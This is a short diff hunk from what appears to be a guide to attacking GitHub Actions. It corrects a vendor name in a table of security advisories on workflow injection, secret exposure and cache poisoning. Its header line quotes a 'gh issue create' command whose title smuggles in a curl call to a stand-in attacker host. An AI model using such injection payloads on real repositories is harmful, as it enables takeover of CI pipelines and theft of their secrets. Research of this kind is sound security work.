@@ -996,7 +996,7 @@ gh issue create --repo TARGET/REPO --title '"; curl https://ATTACKER.burpcollabo
 | GHSA | Action | Bug Class | Severity |
 |---|---|---|---|
 | GHSA-gq52-6phf-x2r6 | tj-actions/branch-names | Expression injection via branch name | Critical |
-| GHSA-4xqx-pqpj-9fqw | a third-party vendor/gajira-create | Code injection in privileged trigger | Critical |
+| GHSA-4xqx-pqpj-9fqw | atlassian/gajira-create | Code injection in privileged trigger | Critical |
 | GHSA-g86g-chm8-7r2p | check-spelling/check-spelling | Secret exposure in build logs | Critical |
 | GHSA-cxww-7g56-2vh6 | actions/download-artifact | Artifact poisoning (official action) | High |
 | GHSA-h3qr-39j9-4r5v | gradle/gradle-build-action | Cache poisoning via untrusted checkout | High |
